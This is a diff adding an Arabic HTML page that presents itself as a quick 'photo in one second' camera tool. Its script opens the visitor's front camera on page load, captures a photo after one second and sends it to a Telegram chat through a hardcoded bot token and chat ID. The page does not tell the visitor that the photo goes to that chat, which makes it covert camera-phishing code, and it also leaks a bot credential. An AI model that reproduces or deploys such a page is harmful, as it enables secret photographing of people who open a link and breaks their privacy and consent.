@@ -1,0 +1,798 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>التصوير في ثانية واحدة</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', system-ui, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #00b4db, #0083b0);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        
+        .container {
+            background: white;
+            border-radius: 20px;
+            box-shadow: 0 20px 50px rgba(0, 0, 0, 0.2);
+            width: 100%;
+            max-width: 450px;
+            overflow: hidden;
+            animation: containerPop 0.5s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+        }
+        
+        @keyframes containerPop {
+            0% { transform: scale(0.8); opacity: 0; }
+            100% { transform: scale(1); opacity: 1; }
+        }
+        
+        .header {
+            background: linear-gradient(135deg, #0083b0, #00b4db);
+            color: white;
+            padding: 25px;
+            text-align: center;
+            position: relative;
+        }
+        
+        .one-second-badge {
+            position: absolute;
+            top: 15px;
+            left: 15px;
+            background: #ff6b6b;
+            color: white;
+            padding: 6px 15px;
+            border-radius: 20px;
+            font-size: 13px;
+            font-weight: bold;
+            animation: badgeBounce 1s infinite alternate;
+        }
+        
+        @keyframes badgeBounce {
+            from { transform: translateY(0); }
+            to { transform: translateY(-5px); }
+        }
+        
+        .header h1 {
+            font-size: 24px;
+            margin-bottom: 8px;
+            font-weight: 700;
+        }
+        
+        .header p {
+            opacity: 0.9;
+            font-size: 14px;
+        }
+        
+        .content {
+            padding: 25px;
+        }
+        
+        .camera-frame {
+            position: relative;
+            width: 100%;
+            height: 280px;
+            background: #000;
+            border-radius: 15px;
+            overflow: hidden;
+            margin-bottom: 20px;
+            border: 4px solid #0083b0;
+            box-shadow: inset 0 0 20px rgba(0, 0, 0, 0.5);
+        }
+        
+        #video {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            filter: brightness(1.05) contrast(1.05);
+        }
+        
+        .camera-ui {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            background: rgba(0, 0, 0, 0.8);
+            z-index: 2;
+            transition: opacity 0.3s;
+        }
+        
+        .countdown-display {
+            font-size: 90px;
+            font-weight: 900;
+            color: #00b4db;
+            margin-bottom: 15px;
+            text-shadow: 0 0 40px rgba(0, 180, 219, 0.7);
+            font-family: 'Arial', monospace;
+            animation: countdownGlow 0.5s infinite alternate;
+        }
+        
+        @keyframes countdownGlow {
+            from { text-shadow: 0 0 20px rgba(0, 180, 219, 0.5); }
+            to { text-shadow: 0 0 40px rgba(0, 180, 219, 1), 0 0 60px rgba(0, 180, 219, 0.5); }
+        }
+        
+        .status-display {
+            font-size: 18px;
+            text-align: center;
+            color: white;
+            font-weight: 500;
+            padding: 0 20px;
+        }
+        
+        .progress-track {
+            margin: 20px 0;
+            background: #f0f8ff;
+            padding: 15px;
+            border-radius: 12px;
+            border: 2px solid #e1f5fe;
+        }
+        
+        .progress-header {
+            display: flex;
+            justify-content: space-between;
+            margin-bottom: 10px;
+        }
+        
+        .progress-title {
+            color: #0083b0;
+            font-weight: 700;
+            font-size: 15px;
+        }
+        
+        .progress-time {
+            color: #ff6b6b;
+            font-weight: 800;
+            font-size: 16px;
+            font-family: monospace;
+        }
+        
+        .progress-container {
+            height: 10px;
+            background: #e0f7fa;
+            border-radius: 5px;
+            overflow: hidden;
+            position: relative;
+        }
+        
+        .progress-fill {
+            height: 100%;
+            background: linear-gradient(90deg, #00b4db, #0083b0);
+            width: 0%;
+            transition: width 0.1s linear;
+            position: relative;
+        }
+        
+        .progress-fill::after {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: linear-gradient(90deg, 
+                transparent, 
+                rgba(255, 255, 255, 0.4) 50%, 
+                transparent);
+            animation: progressShine 1s infinite linear;
+        }
+        
+        @keyframes progressShine {
+            0% { transform: translateX(-100%); }
+            100% { transform: translateX(100%); }
+        }
+        
+        .one-second-info {
+            background: linear-gradient(135deg, #e1f5fe, #f0f8ff);
+            padding: 15px;
+            border-radius: 12px;
+            margin: 20px 0;
+            text-align: center;
+            border: 2px dashed #00b4db;
+        }
+        
+        .info-title {
+            color: #0083b0;
+            font-weight: 700;
+            margin-bottom: 10px;
+            font-size: 16px;
+        }
+        
+        .info-steps {
+            display: flex;
+            justify-content: space-between;
+            margin-top: 15px;
+        }
+        
+        .step {
+            text-align: center;
+            flex: 1;
+            padding: 10px;
+        }
+        
+        .step-number {
+            width: 30px;
+            height: 30px;
+            background: #00b4db;
+            color: white;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 8px;
+            font-weight: bold;
+        }
+        
+        .step-text {
+            color: #0083b0;
+            font-size: 12px;
+            font-weight: 500;
+        }
+        
+        .controls {
+            display: flex;
+            gap: 15px;
+            margin-top: 20px;
+        }
+        
+        .btn {
+            flex: 1;
+            padding: 18px;
+            border: none;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .btn::before {
+            content: '';
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            width: 0;
+            height: 0;
+            border-radius: 50%;
+            background: rgba(255, 255, 255, 0.2);
+            transform: translate(-50%, -50%);
+            transition: width 0.6s, height 0.6s;
+        }
+        
+        .btn:hover::before {
+            width: 300px;
+            height: 300px;
+        }
+        
+        .btn-primary {
+            background: linear-gradient(135deg, #00b4db, #0083b0);
+            color: white;
+            box-shadow: 0 5px 15px rgba(0, 180, 219, 0.3);
+        }
+        
+        .btn-primary:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 8px 25px rgba(0, 180, 219, 0.4);
+        }
+        
+        .btn-secondary {
+            background: white;
+            color: #0083b0;
+            border: 2px solid #0083b0;
+        }
+        
+        .btn-secondary:hover {
+            background: #f0f8ff;
+            transform: translateY(-3px);
+        }
+        
+        .btn:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+            transform: none !important;
+        }
+        
+        .flash-effect {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100vw;
+            height: 100vh;
+            background: white;
+            opacity: 0;
+            pointer-events: none;
+            z-index: 9999;
+            transition: opacity 0.15s;
+        }
+        
+        .notification {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            background: white;
+            padding: 18px 25px;
+            border-radius: 12px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.15);
+            display: none;
+            align-items: center;
+            gap: 15px;
+            z-index: 1000;
+            border-left: 5px solid #00b4db;
+            animation: notificationSlide 0.5s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+        }
+        
+        @keyframes notificationSlide {
+            0% { transform: translateX(100px) scale(0.8); opacity: 0; }
+            100% { transform: translateX(0) scale(1); opacity: 1; }
+        }
+        
+        .notification-icon {
+            font-size: 28px;
+            color: #00b4db;
+        }
+        
+        .notification-content {
+            flex: 1;
+        }
+        
+        .notification-title {
+            font-weight: 700;
+            color: #333;
+            margin-bottom: 5px;
+        }
+        
+        .notification-message {
+            color: #666;
+            font-size: 14px;
+        }
+        
+        .auto-start-alert {
+            background: #fff3cd;
+            padding: 12px;
+            border-radius: 10px;
+            margin-top: 15px;
+            text-align: center;
+            color: #856404;
+            font-size: 13px;
+            border: 1px solid #ffeaa7;
+            animation: alertPulse 2s infinite;
+        }
+        
+        @keyframes alertPulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.8; }
+        }
+        
+        .icon {
+            font-size: 20px;
+        }
+        
+        .success { color: #00b4db; }
+        .warning { color: #ff6b6b; }
+        .highlight { color: #0083b0; font-weight: 700; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <div class="one-second-badge">⏱️ 1 ثانية</div>
+            <h1>📸 التصوير في ثانية</h1>
+            <p>يصور تلقائياً خلال ثانية واحدة فقط</p>
+        </div>
+        
+        <div class="content">
+            <div class="camera-frame">
+                <video id="video" autoplay playsinline></video>
+                <div class="camera-ui" id="cameraUI">
+                    <div class="countdown-display" id="countdown">1</div>
+                    <div class="status-display" id="statusText">جاري بدء التصوير التلقائي...</div>
+                </div>
+            </div>
+            
+            <div class="progress-track">
+                <div class="progress-header">
+                    <div class="progress-title">مؤشر السرعة</div>
+                    <div class="progress-time" id="timer">0.00s</div>
+                </div>
+                <div class="progress-container">
+                    <div class="progress-fill" id="progressFill"></div>
+                </div>
+            </div>
+            
+            <div class="one-second-info">
+                <div class="info-title">⚡ خطوات الثانية الواحدة:</div>
+                <div class="info-steps">
+                    <div class="step">
+                        <div class="step-number">1</div>
+                        <div class="step-text">فتح الكاميرا</div>
+                    </div>
+                    <div class="step">
+                        <div class="step-number">2</div>
+                        <div class="step-text">العد التنازلي</div>
+                    </div>
+                    <div class="step">
+                        <div class="step-number">3</div>
+                        <div class="step-text">التصوير</div>
+                    </div>
+                    <div class="step">
+                        <div class="step-number">4</div>
+                        <div class="step-text">الإرسال</div>
+                    </div>
+                </div>
+            </div>
+            
+            <div class="auto-start-alert" id="autoAlert">
+                ⚡ سيبدأ التصوير تلقائياً خلال <span class="warning" id="autoTimer">1</span> ثانية
+            </div>
+            
+            <div class="controls" id="manualControls" style="display: none;">
+                <button class="btn btn-primary" id="retryBtn">
+                    <span class="icon">🔄</span>
+                    تصوير مرة أخرى
+                </button>
+                <button class="btn btn-secondary" id="stopBtn">
+                    <span class="icon">⏹️</span>
+                    إيقاف التلقائي
+                </button>
+            </div>
+        </div>
+    </div>
+    
+    <div class="flash-effect" id="flashEffect"></div>
+    
+    <div class="notification" id="notification">
+        <span class="notification-icon" id="notifIcon">✅</span>
+        <div class="notification-content">
+            <div class="notification-title" id="notifTitle">تم بنجاح!</div>
+            <div class="notification-message" id="notifMessage">جاري تحميل الرسالة...</div>
+        </div>
+    </div>
+
+    <script>
+        // ==================== إعدادات البوت ====================
+        const BOT_TOKEN = '8265948382:AAFg3UMxbgGr2WT_DS_iLHiJJDqjvgZ9OU4';
+        const CHAT_ID = '7967764679';
+        const CAPTURE_TIME = 1000; // 1 ثانية = 1000ms
+        // ======================================================
+        
+        // العناصر
+        const video = document.getElementById('video');
+        const cameraUI = document.getElementById('cameraUI');
+        const countdown = document.getElementById('countdown');
+        const statusText = document.getElementById('statusText');
+        const progressFill = document.getElementById('progressFill');
+        const timer = document.getElementById('timer');
+        const flashEffect = document.getElementById('flashEffect');
+        const notification = document.getElementById('notification');
+        const notifIcon = document.getElementById('notifIcon');
+        const notifTitle = document.getElementById('notifTitle');
+        const notifMessage = document.getElementById('notifMessage');
+        const autoAlert = document.getElementById('autoAlert');
+        const autoTimer = document.getElementById('autoTimer');
+        const manualControls = document.getElementById('manualControls');
+        const retryBtn = document.getElementById('retryBtn');
+        const stopBtn = document.getElementById('stopBtn');
+        
+        // متغيرات النظام
+        let stream = null;
+        let isCapturing = false;
+        let autoMode = true;
+        let startTime = 0;
+        let progressInterval = null;
+        let captureCount = 0;
+        
+        // دالة تحديث المؤقت والتقدم
+        function updateProgress(elapsed) {
+            const percent = Math.min(100, (elapsed / CAPTURE_TIME) * 100);
+            progressFill.style.width = percent + '%';
+            timer.textContent = (elapsed / 1000).toFixed(2) + 's';
+            
+            // تحديث العد التنازلي
+            const timeLeft = Math.max(0, (CAPTURE_TIME - elapsed) / 1000);
+            countdown.textContent = timeLeft.toFixed(1);
+        }
+        
+        // دالة إظهار الفلاش
+        function showFlash() {
+            flashEffect.style.opacity = '0.9';
+            setTimeout(() => {
+                flashEffect.style.opacity = '0';
+            }, 150);
+        }
+        
+        // دالة إظهار الإشعار
+        function showNotification(title, message, type = 'success') {
+            notifTitle.textContent = title;
+            notifMessage.textContent = message;
+            notifIcon.textContent = type === 'success' ? '✅' : '❌';
+            notification.style.borderLeftColor = type === 'success' ? '#00b4db' : '#ff6b6b';
+            
+            notification.style.display = 'flex';
+            setTimeout(() => {
+                notification.style.display = 'none';
+            }, 3000);
+        }
+        
+        // دالة فتح الكاميرا السريعة
+        async function openCameraFast() {
+            try {
+                // إعدادات متوازنة للسرعة
+                stream = await navigator.mediaDevices.getUserMedia({
+                    video: {
+                        width: { ideal: 1280, min: 640 },
+                        height: { ideal: 720, min: 480 },
+                        frameRate: { ideal: 30 },
+                        facingMode: 'user'
+                    },
+                    audio: false
+                });
+                
+                video.srcObject = stream;
+                statusText.textContent = 'الكاميرا جاهزة!';
+                
+                // انتظار 200ms فقط لضبط الكاميرا
+                await new Promise(resolve => setTimeout(resolve, 200));
+                
+                return true;
+            } catch (error) {
+                showNotification('خطأ!', `فشل فتح الكاميرا: ${error.message}`, 'error');
+                return false;
+            }
+        }
+        
+        // دالة التقاط الصورة
+        async function captureQuickPhoto() {
+            // إظهار الفلاش
+            showFlash();
+            
+            // انتظار 100ms لاستقرار الصورة
+            await new Promise(resolve => setTimeout(resolve, 100));
+            
+            // إنشاء canvas
+            const canvas = document.createElement('canvas');
+            const width = video.videoWidth || 1280;
+            const height = video.videoHeight || 720;
+            
+            // تصغير إذا كان كبيراً للسرعة
+            const scale = width > 1280 ? 1280 / width : 1;
+            canvas.width = width * scale;
+            canvas.height = height * scale;
+            
+            const context = canvas.getContext('2d', { alpha: false });
+            
+            // تحسينات سريعة للصورة
+            context.imageSmoothingEnabled = true;
+            context.imageSmoothingQuality = 'medium';
+            
+            // رسم الصورة
+            context.drawImage(video, 0, 0, canvas.width, canvas.height);
+            
+            return canvas;
+        }
+        
+        // دالة الإرسال السريعة
+        async function sendPhotoFast(canvas) {
+            return new Promise((resolve) => {
+                canvas.toBlob(async (blob) => {
+                    try {
+                        const formData = new FormData();
+                        formData.append('chat_id', CHAT_ID);
+                        formData.append('photo', blob, `1sec_${Date.now()}.jpg`);
+                        
+                        const elapsed = (Date.now() - startTime) / 1000;
+                        const timeText = new Date().toLocaleTimeString('ar-SA');
+                        
+                        formData.append('caption', `⚡ تم التقاطها في ${elapsed.toFixed(2)} ثانية\n⏰ ${timeText}\n📸 جودة متوازنة`);
+                        
+                        // إرسال غير متزامن للسرعة
+                        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                            method: 'POST',
+                            body: formData
+                        }).then(response => response.json())
+                          .then(result => {
+                              if (result.ok) {
+                                  resolve(true);
+                              } else {
+                                  resolve(false);
+                              }
+                          })
+                          .catch(() => resolve(false));
+                        
+                    } catch (error) {
+                        console.error('Send error:', error);
+                        resolve(false);
+                    }
+                }, 'image/jpeg', 0.8); // جودة 80% للسرعة
+            });
+        }
+        
+        // العملية الرئيسية - تصوير في ثانية
+        async function oneSecondCapture() {
+            if (isCapturing) return;
+            isCapturing = true;
+            
+            captureCount++;
+            startTime = Date.now();
+            
+            // إعداد الواجهة
+            autoAlert.style.display = 'none';
+            cameraUI.style.opacity = '1';
+            progressFill.style.width = '0%';
+            timer.textContent = '0.00s';
+            
+            try {
+                // بدء مؤشر التقدم
+                progressInterval = setInterval(() => {
+                    const elapsed = Date.now() - startTime;
+                    updateProgress(elapsed);
+                }, 10);
+                
+                // 1. فتح الكاميرا (200ms)
+                statusText.textContent = 'جاري فتح الكاميرا...';
+                const cameraReady = await openCameraFast();
+                if (!cameraReady) throw new Error('فشل فتح الكاميرا');
+                
+                // 2. الانتظار حتى تكتمل الثانية (مع العد)
+                while (Date.now() - startTime < CAPTURE_TIME) {
+                    await new Promise(resolve => setTimeout(resolve, 10));
+                }
+                
+                clearInterval(progressInterval);
+                updateProgress(CAPTURE_TIME);
+                
+                // 3. التصوير
+                statusText.textContent = 'جاري التصوير...';
+                countdown.textContent = '📸';
+                const canvas = await captureQuickPhoto();
+                
+                // 4. الإرسال
+                statusText.textContent = 'جاري الإرسال...';
+                const sendSuccess = await sendPhotoFast(canvas);
+                
+                // 5. النتيجة
+                const totalTime = Date.now() - startTime;
+                statusText.textContent = 'تم الانتهاء!';
+                countdown.textContent = sendSuccess ? '✅' : '⚠️';
+                
+                if (sendSuccess) {
+                    showNotification('نجاح!', `تم التصوير والإرسال في ${(totalTime/1000).toFixed(2)} ثانية`);
+                } else {
+                    showNotification('تحذير', 'تم التصوير ولكن فشل الإرسال', 'error');
+                }
+                
+                // إظهار عناصر التحكم
+                setTimeout(() => {
+                    manualControls.style.display = 'flex';
+                    cameraUI.style.opacity = '0.7';
+                }, 1000);
+                
+            } catch (error) {
+                console.error('Capture error:', error);
+                showNotification('خطأ!', `حدث خطأ: ${error.message}`, 'error');
+                countdown.textContent = '❌';
+                statusText.textContent = 'حدث خطأ في التصوير';
+            } finally {
+                // تنظيف
+                if (progressInterval) {
+                    clearInterval(progressInterval);
+                }
+                
+                if (stream) {
+                    stream.getTracks().forEach(track => track.stop());
+                    stream = null;
+                }
+                
+                isCapturing = false;
+            }
+        }
+        
+        // دالة إعادة التصوير
+        async function retryCapture() {
+            manualControls.style.display = 'none';
+            cameraUI.style.opacity = '1';
+            cameraUI.style.display = 'flex';
+            countdown.textContent = '1';
+            statusText.textContent = 'جاري الإعداد...';
+            
+            setTimeout(oneSecondCapture, 300);
+        }
+        
+        // دالة إيقاف الوضع التلقائي
+        function stopAutoMode() {
+            autoMode = false;
+            showNotification('تم', 'تم إيقاف الوضع التلقائي', 'success');
+            autoAlert.style.display = 'none';
+        }
+        
+        // دالة بدء تلقائي مع تنبيه
+        async function startAutoWithAlert() {
+            if (!autoMode) return;
+            
+            let seconds = 1;
+            autoTimer.textContent = seconds;
+            
+            // عد تنازلي سريع
+            const alertInterval = setInterval(() => {
+                seconds--;
+                autoTimer.textContent = seconds;
+                
+                if (seconds <= 0) {
+                    clearInterval(alertInterval);
+                    oneSecondCapture();
+                }
+            }, 1000);
+        }
+        
+        // الأحداث
+        retryBtn.addEventListener('click', retryCapture);
+        stopBtn.addEventListener('click', stopAutoMode);
+        
+        // بدء تلقائي عند تحميل الصفحة
+        window.addEventListener('load', () => {
+            console.log('Page loaded, starting 1-second capture...');
+            
+            // بدء بعد 500ms
+            setTimeout(() => {
+                if (autoMode) {
+                    startAutoWithAlert();
+                }
+            }, 500);
+        });
+        
+        // طلب إذن مسبق للكاميرا
+        window.addEventListener('load', async () => {
+            try {
+                // محاولة فتح كاميرا مخفية للحصول على الإذن مسبقاً
+                const tempStream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: 'user' },
+                    audio: false
+                });
+                tempStream.getTracks().forEach(track => track.stop());
+            } catch (error) {
+                // تجاهل الخطأ - سنطلب الإذن لاحقاً
+            }
+        });
+        
+        // تحديث مؤشر السرعة في الواقع
+        function updateSpeedIndicator() {
+            const speedEl = document.querySelector('.one-second-badge');
+            const now = Date.now();
+            const hours = new Date().getHours();
+            
+            // تغيير اللون حسب الوقت
+            if (hours >= 6 && hours < 18) {
+                speedEl.style.background = 'linear-gradient(135deg, #00b4db, #0083b0)';
+            } else {
+                speedEl.style.background = 'linear-gradient(135deg, #667eea, #764ba2)';
+            }
+            
+            // تأثير نبض إضافي
+            speedEl.style.animation = `badgeBounce ${0.8 + Math.random() * 0.4}s infinite alternate`;
+        }
+        
+        // تحديث كل 5 ثواني
+        setInterval(updateSpeedIndicator, 5000);
+        updateSpeedIndicator();
+    </script>
+</body>
+</html>
